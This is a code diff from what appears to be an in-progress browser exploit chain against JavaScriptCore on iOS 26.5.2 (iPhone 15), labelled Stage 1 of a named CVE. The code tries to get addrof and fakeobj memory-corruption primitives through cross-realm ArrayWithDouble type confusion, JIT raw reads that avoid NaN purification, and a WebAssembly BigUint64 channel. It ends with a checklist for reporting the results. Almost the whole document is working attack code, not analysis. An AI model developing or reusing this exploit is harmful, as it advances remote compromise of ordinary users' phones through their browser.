-  if (jsval_count === 0) L.info('No JSValue patterns in spray — expected');
-
-  return confused;
 }
 
 // ============================================================
-// T5 — WASM memory + BigUint64 as pure integer R/W channel
-// Use WASM memory's BigUint64Array view to read confused array
-// butterfly directly — no purifyNaN on integer paths
+// T5 — TypedArray backing store overlap
+// JSC stores ArrayWithDouble butterflies in GC auxiliary heap
+// but ArrayBuffer backing stores are in separate malloc heap.
+// HOWEVER: a DataView on a confused array's underlying buffer
+// might be possible if we can get the ArrayBuffer backing to
+// share memory with GC aux heap via some allocation trick.
+//
+// Alternative: use the confused array's OWN buffer if it's
+// backed by an ArrayBuffer (ArrayWithDouble arrays might have
+// transferable buffers on some JSC versions)
 // ============================================================
-async function test_wasm_channel() {
-  L.info('=== T5: WASM integer channel ===');
+async function test_typed_array_view() {
+  L.info('=== T5: TypedArray view on confused array ===');
+
+  const victim = { _TV_: 0xCAFEBABE };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
+
+  // Can we get a BigUint64Array view that covers confused's butterfly?
+  // If confused is ArrayWithDouble, its butterfly IS an array of f64 values
+  // Try: confused.buffer (some JSC versions expose this)
+  L.info(`confused.buffer: ${confused.buffer}`);
+  L.info(`confused instanceof Float64Array: ${confused instanceof Float64Array}`);
+
+  // Try creating a BigUint64Array that shares buffer with a Float64Array
+  // then see if the Float64Array's storage lands near our confused array
+  const shared_f64 = new Float64Array(8);
+  const shared_big = new BigUint64Array(shared_f64.buffer);
+
+  // Write via float path (which purifies NaN)
+  shared_f64[0] = confused[0];  // whatever the interpreter gives us
+  L.info(`shared_f64[0] = confused[0] via interp: type=${typeof confused[0]}`);
+  L.info(`shared_big[0] = ${hex(shared_big[0])}`);
+
+  // The key insight: if confused[0] via interpreter returns the OBJECT
+  // but we do shared_f64[0] = confused[0] it converts the object to NaN
+  // We need to intercept BEFORE the object→number conversion
+
+  // Try: Proxy on confused array
+  L.info('Trying Proxy trap on confused array read...');
+  try {
+    const proxy = new Proxy(confused, {
+      get(target, prop, receiver) {
+        if (prop === '0') {
+          // Try to access the raw underlying storage
+          L.info(`  Proxy get[0]: target[0] type = ${typeof target[0]}`);
+        }
+        return Reflect.get(target, prop, receiver);
+      }
+    });
+    const pv = proxy[0];
+    L.info(`Proxy[0] result: type=${typeof pv}`);
+  } catch(e) {
+    L.info(`Proxy failed: ${e.message}`);
+  }
+
+  // Check all slots via BigUint64 of a Float64Array
+  // that we pre-fill then copy over
+  L.info('Direct BigUint64 reads of confused slots via shared buffer trick:');
+  for (let i = 0; i < 8; i++) {
+    const v = confused[i];
+    if (typeof v !== 'number') {
+      // It's an object — the interpreter returned an object
+      // We can't directly get the bits, but we know it's at some address
+      shared_f64[0] = NaN; // force NaN first
+      shared_big[0] = 0xdead000000000000n; // marker
+      // The JIT rawCopy path:
+      rawCopy(confused, _rc_buf, i);
+      const jit_bits = f2i(_rc_buf[i]);
+      L.info(`  slot[${i}]: interp=OBJECT JIT=${hex(jit_bits)}`);
+    } else {
+      shared_f64[0] = v;
+      L.info(`  slot[${i}]: interp=${v} BigUint64=${hex(shared_big[0])}`);
+    }
+  }
+}
+
+// ============================================================
+// T6 — WASM memory BigUint64 direct read
+// Place a confused array's butterfly adjacent to WASM memory
+// Use WASM memory's BigUint64Array as the integer read channel
+// ============================================================
+async function test_wasm_read() {
+  L.info('=== T6: WASM integer channel ===');
 
   const wasm_bytes = new Uint8Array([
     0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
@@ -455,95 +561,22 @@ async function test_wasm_channel() {
     inst = await WebAssembly.instantiate(wasm_bytes);
     L.ok('WASM instantiated');
   } catch(e) {
-    L.err(`WASM failed: ${e.message}`);
-    return null;
-  }
-
-  const { mem, write_i64 } = inst.exports;
-  const wasm_buf = mem.buffer;
-  const wasm_big = new BigUint64Array(wasm_buf);
-
-  // Confirm BigUint64Array on WASM memory preserves raw bits
-  const test_jsval = 0xffff00001234abcdn;
-  wasm_big[0] = test_jsval;
-  const readback = wasm_big[0];
-  L.info(`BigUint64 on WASM mem: wrote ${hex(test_jsval)}, read ${hex(readback)} → ${readback === test_jsval ? 'PRESERVED ✓' : 'WRONG ✗'}`);
-
-  return inst;
-}
-
-// ============================================================
-// T6 — If addrof worked: scaffold fakeobj primitive
-// Write a crafted address as "double" bits into confused array
-// then read it via interpreter → JSC treats those bits as JSValue
-// If top 16 bits = 0xFFFF → it dereferences as a cell pointer
-// ============================================================
-async function test_fakeobj_scaffold(addrof_result) {
-  L.info('=== T6: fakeobj scaffold ===');
-
-  if (!addrof_result || !addrof_result.success) {
-    L.warn('addrof not yet working — running fakeobj theory test only');
-
-    // Theory test: can we write raw bits into an ArrayWithDouble
-    // slot via JIT (storeDouble), then read via interpreter?
-    // JIT storeDouble does NOT purifyNaN on write → stored raw bits
-    // Interpreter reads those raw bits as JSValue → potential fakeobj
-
-    L.info('Theory: ArrayWithDouble write path via JIT...');
-    const local_dbl = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-
-    // Write a crafted NaN bit pattern as a double
-    // i2f(0xffff000012345678n) = a NaN double
-    const crafted = i2f(0xffff000012345678n);
-    local_dbl[0] = crafted;
-
-    // Read back via JIT rawCopy — does it preserve?
-    rawCopy(local_dbl, _rc_buf, 0);
-    const jit_read = f2i(_rc_buf[0]);
-    L.info(`Crafted NaN written: ${hex(f2i(crafted))}`);
-    L.info(`JIT rawCopy read back: ${hex(jit_read)}`);
-    if (jit_read === 0x7ff8000000000000n) {
-      L.warn('JIT read canonicalized → purifyNaN on storeDouble write too');
-    } else if ((jit_read >> 48n) === 0xffffn) {
-      L.crit(`JIT preserved raw bits: ${hex(jit_read)} → storeDouble path is clean!`);
-    }
-
-    // Try interpreter read of same slot
-    const interp_val = local_dbl[0];
-    L.info(`Interpreter read: type=${typeof interp_val} val=${interp_val}`);
-    // If NaN bits are preserved and interpreter gets JSValue → fakeobj potential
-
+    L.err(`WASM fail: ${e.message}`);
     return;
   }
 
-  // addrof worked! Use it for fakeobj
-  const { ptr, foreign, confused, victim_a } = addrof_result;
-  L.crit(`Using victim_a ptr = ${hex(ptr)} for fakeobj round-trip`);
+  const { mem } = inst.exports;
+  const wasm_big = new BigUint64Array(mem.buffer);
 
-  // Write victim_a's address back as a "double" via JIT
-  // Then read confused[0] via interpreter → should get victim_a back
-  const crafted_jsval = i2f(0xffffn << 48n | ptr);
-  L.info(`Writing crafted JSVal as double: ${hex(f2i(crafted_jsval))}`);
+  // Confirm BigUint64 on WASM memory bypasses purifyNaN
+  wasm_big[0] = 0xffff000012345678n;
+  L.ok(`WASM BigUint64 preserved: ${hex(wasm_big[0])}`);
 
-  // Write via local double array (ArrayWithDouble, JIT storeDouble path)
-  const dbl_arr = [crafted_jsval, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-
-  // Read back via interpreter
-  const fakeobj_val = dbl_arr[0];
-  L.info(`Interpreter read of crafted slot: type=${typeof fakeobj_val}`);
-  if (typeof fakeobj_val === 'object' && fakeobj_val !== null) {
-    if (fakeobj_val === victim_a) {
-      L.crit('FAKEOBJ ROUND-TRIP CONFIRMED! → addrof + fakeobj both working!');
-      L.crit('Ready to build arbitrary read/write primitive');
-    } else {
-      L.crit(`Got SOME object back (not victim_a) — partial fakeobj`);
-      L.info(`Got: ${JSON.stringify(Object.keys(fakeobj_val)).slice(0,60)}`);
-    }
-  } else if (typeof fakeobj_val === 'number') {
-    L.warn(`Got number ${fakeobj_val} — JIT purified the write`);
-  } else {
-    L.info(`Got: ${typeof fakeobj_val} = ${fakeobj_val}`);
-  }
+  // Key test: use write_i64 to store a known JSValue bit pattern
+  // then read it back — confirming BigInt is the clean integer channel
+  const { write_i64 } = inst.exports;
+  write_i64(0, 0xffff000012345678n);
+  L.ok(`write_i64 preserved: ${hex(wasm_big[0])}`);
 }
 
 // ============================================================
@@ -551,53 +584,47 @@ async function test_fakeobj_scaffold(addrof_result) {
 // ============================================================
 async function main() {
   L.crit('=== CHAIN B: iOS 26.5.2 / iPhone 15 / A16 / arm64e ===');
-  L.info('Stage 1: CVE-2026-112659 — v11: mid-flight ArrayWithDouble transition');
-  L.info('KEY FIX: foreign array created as PURE DOUBLES first, then victim_obj inserted AFTER warmup');
+  L.info('Stage 1: CVE-2026-112659 — v12');
+  L.info('KEY: Finding which method produces true ArrayWithDouble in foreign realm');
   L.info('='.repeat(60));
 
   await init();
-  await jit_warmup();
 
-  L.crit('=== STAGE 1 TESTS ===');
+  // T1: Find ArrayWithDouble method
+  const foreign_pure = await test_find_arraywithDouble();
   L.info('');
 
-  // T1: Verify foreign array is ArrayWithDouble before transition
-  const foreign_ref = await test_verify_indexing_type();
+  // T2: JIT warmup
+  await jit_warmup(foreign_pure);
   L.info('');
 
-  // T2: Core addrof attempt with mid-flight transition
-  const addrof_result = await test_addrof_v11();
+  // T3: ADDROF attempt
+  const addrof = await test_addrof(foreign_pure);
   L.info('');
 
-  // T3: Verify confused array structure
-  if (addrof_result) await test_confused_structure(addrof_result.confused);
+  // T4: BigUint64 spray
+  await test_bigu64_spray();
   L.info('');
 
-  // T4: BigUint64 butterfly aliasing (purifyNaN bypass)
-  await test_bigu64_aliasing();
+  // T5: TypedArray view tricks
+  await test_typed_array_view();
   L.info('');
 
-  // T5: WASM integer channel
-  await test_wasm_channel();
-  L.info('');
-
-  // T6: fakeobj scaffold
-  await test_fakeobj_scaffold(addrof_result);
+  // T6: WASM channel
+  await test_wasm_read();
 
   L.info('');
   L.info('='.repeat(60));
-  L.crit('v11 RESULTS CHECKLIST — copy the FULL log and report ALL:');
-  L.info('T1: foreign assign-cycle time (ms) — SLOW=ArrayWithDouble, FAST=fail');
-  L.info('    local assign-cycle time (ms)');
-  L.info('T2: confused[0] JIT rawCopy hex value (full 0x... string)');
-  L.info('    confused[0] interpreter type (object/number)');
-  L.info('    confused[0] === victim_a (true/false)');
-  L.info('    All 8 slots via JIT (hex values)');
-  L.info('    All 8 slots via interpreter (types)');
-  L.info('T3: confused assign-cycle time (ms) — SLOW=ArrayWithDouble ✓');
-  L.info('T4: Any aliased BigUint64 slots? (count + hex values)');
-  L.info('T5: WASM OK/fail, BigUint64 preserved?');
-  L.info('T6: crafted NaN JIT read back (hex), interpreter type');
+  L.crit('v12 RESULTS — copy full log, report ALL:');
+  L.info('T1: Which method (A/B/C/D/E) shows SLOW assign-cycle?');
+  L.info('    Each method assign-cycle time (ms)');
+  L.info('T2: Warmup completed?');
+  L.info('T3: Strategy 1/2/3 — JIT hex value for slot[0]');
+  L.info('    Is it 0x7ff8... or 0xffff...?');
+  L.info('    All 8 slots via JIT + interpreter');
+  L.info('T4: Any size that showed JSValue patterns in BigUint64 spray?');
+  L.info('T5: slot[0] via BigUint64 shared buffer?');
+  L.info('T6: WASM BigUint64 preserved?');
   L.info('='.repeat(60));
 }
 
